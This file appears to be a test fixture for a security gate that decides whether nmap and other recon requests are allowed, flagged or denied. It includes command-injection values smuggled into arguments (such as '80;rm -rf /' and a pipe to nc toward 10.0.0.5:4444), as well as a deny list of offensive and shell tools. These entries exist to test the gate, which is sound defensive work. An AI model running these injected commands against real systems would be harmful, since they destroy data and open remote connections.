@@ -1,0 +1,979 @@
+{
+ "commands": [
+  {
+   "id": "benign-01",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "benign-02",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "1-100"
+    ]
+   }
+  },
+  {
+   "id": "benign-03",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-sT",
+     "-p",
+     "22,80,443"
+    ]
+   }
+  },
+  {
+   "id": "benign-04",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-Pn",
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "benign-05",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "192.0.2.1",
+    "parameters": [
+     "-F"
+    ]
+   }
+  },
+  {
+   "id": "benign-06",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "nmap",
+    "action": "service_detection",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-sV",
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "benign-07",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "traceroute",
+    "action": "trace_route",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-n"
+    ]
+   }
+  },
+  {
+   "id": "benign-08",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "dig",
+    "action": "dns_lookup",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-x"
+    ]
+   }
+  },
+  {
+   "id": "benign-09",
+   "category": "benign",
+   "expected": "ALLOW",
+   "request": {
+    "tool": "whois",
+    "action": "domain_lookup",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "needs_review-01",
+   "category": "needs_review",
+   "expected": "WARNING",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-sU",
+     "-p",
+     "53"
+    ]
+   }
+  },
+  {
+   "id": "needs_review-02",
+   "category": "needs_review",
+   "expected": "WARNING",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-A"
+    ]
+   }
+  },
+  {
+   "id": "needs_review-03",
+   "category": "needs_review",
+   "expected": "WARNING",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-sC"
+    ]
+   }
+  },
+  {
+   "id": "needs_review-04",
+   "category": "needs_review",
+   "expected": "WARNING",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-sF",
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-01",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "8.8.8.8",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-02",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "192.168.140.1",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-03",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "192.168.140.20",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-04",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "127.0.0.1",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-05",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.2",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-06",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.0/24",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-07",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "0.0.0.0/0",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-08",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "google.com",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-09",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "localhost",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "out_of_scope-10",
+   "category": "out_of_scope",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "169.254.169.254",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-01",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-oN",
+     "/etc/passwd"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-02",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-oX",
+     "/tmp/x"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-03",
+   "category": "dangerous_flag",
+   "expected": "WARNING",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-iL",
+     "/etc/hosts"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-04",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "--script=vuln"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-05",
+   "category": "dangerous_flag",
+   "expected": "WARNING",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "--script",
+     "http-shellshock"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-06",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-sI",
+     "10.0.0.5"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-07",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-b",
+     "user@10.0.0.5"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-08",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-iR",
+     "100"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-09",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "--interactive"
+    ]
+   }
+  },
+  {
+   "id": "dangerous_flag-10",
+   "category": "dangerous_flag",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "--datadir",
+     "/tmp"
+    ]
+   }
+  },
+  {
+   "id": "injection-01",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80;rm -rf /"
+    ]
+   }
+  },
+  {
+   "id": "injection-02",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80 && id"
+    ]
+   }
+  },
+  {
+   "id": "injection-03",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "$(id)"
+    ]
+   }
+  },
+  {
+   "id": "injection-04",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "`id`"
+    ]
+   }
+  },
+  {
+   "id": "injection-05",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80|nc 10.0.0.5 4444"
+    ]
+   }
+  },
+  {
+   "id": "injection-06",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80\nid"
+    ]
+   }
+  },
+  {
+   "id": "injection-07",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80",
+     "8.8.8.8"
+    ]
+   }
+  },
+  {
+   "id": "injection-08",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [
+     "-p",
+     "80>/tmp/x"
+    ]
+   }
+  },
+  {
+   "id": "injection-09",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1;id",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "injection-10",
+   "category": "injection",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1 8.8.8.8",
+    "parameters": [
+     "-p",
+     "80"
+    ]
+   }
+  },
+  {
+   "id": "forbidden_tool-01",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "rm",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-02",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "bash",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-03",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "curl",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-04",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "sudo",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-05",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "nc",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-06",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "sqlmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-07",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "hydra",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-08",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "msfconsole",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-09",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "tcpdump",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-10",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "python3",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "forbidden_tool-11",
+   "category": "forbidden_tool",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "exploit",
+    "target": "10.99.99.1",
+    "parameters": []
+   }
+  },
+  {
+   "id": "malformed-01",
+   "category": "malformed",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1"
+   }
+  },
+  {
+   "id": "malformed-02",
+   "category": "malformed",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": [],
+    "shell": "nmap -p 80 10.99.99.1"
+   }
+  },
+  {
+   "id": "malformed-03",
+   "category": "malformed",
+   "expected": "DENY",
+   "request": {
+    "tool": "nmap",
+    "action": "port_scan",
+    "target": "10.99.99.1",
+    "parameters": "-p 80"
+   }
+  }
+ ],
+ "sessions": [
+  {
+   "id": "rate",
+   "limits": {
+    "window": 600,
+    "max_requests": 3,
+    "max_denials": 5,
+    "max_targets": 5
+   },
+   "steps": [
+    {
+     "expected": "ALLOW",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "ALLOW",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "ALLOW",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "DENY",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    }
+   ],
+   "request_numbers": [
+    1,
+    2,
+    3,
+    4
+   ]
+  },
+  {
+   "id": "replay",
+   "limits": {
+    "window": 600,
+    "max_requests": 30,
+    "max_denials": 5,
+    "max_targets": 5
+   },
+   "steps": [
+    {
+     "expected": "ALLOW",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "DENY",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    }
+   ],
+   "request_numbers": [
+    1,
+    1
+   ]
+  },
+  {
+   "id": "probing",
+   "limits": {
+    "window": 600,
+    "max_requests": 30,
+    "max_denials": 3,
+    "max_targets": 5
+   },
+   "steps": [
+    {
+     "expected": "DENY",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "8.8.8.8",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "DENY",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "8.8.8.8",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "DENY",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "8.8.8.8",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "WARNING",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    }
+   ],
+   "request_numbers": [
+    1,
+    2,
+    3,
+    4
+   ]
+  },
+  {
+   "id": "spread",
+   "limits": {
+    "window": 600,
+    "max_requests": 30,
+    "max_denials": 5,
+    "max_targets": 1
+   },
+   "steps": [
+    {
+     "expected": "ALLOW",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "ALLOW",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "10.99.99.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    },
+    {
+     "expected": "WARNING",
+     "request": {
+      "tool": "nmap",
+      "action": "port_scan",
+      "target": "192.0.2.1",
+      "parameters": [
+       "-p",
+       "80"
+      ]
+     }
+    }
+   ],
+   "request_numbers": [
+    1,
+    2,
+    3
+   ]
+  }
+ ]
+}
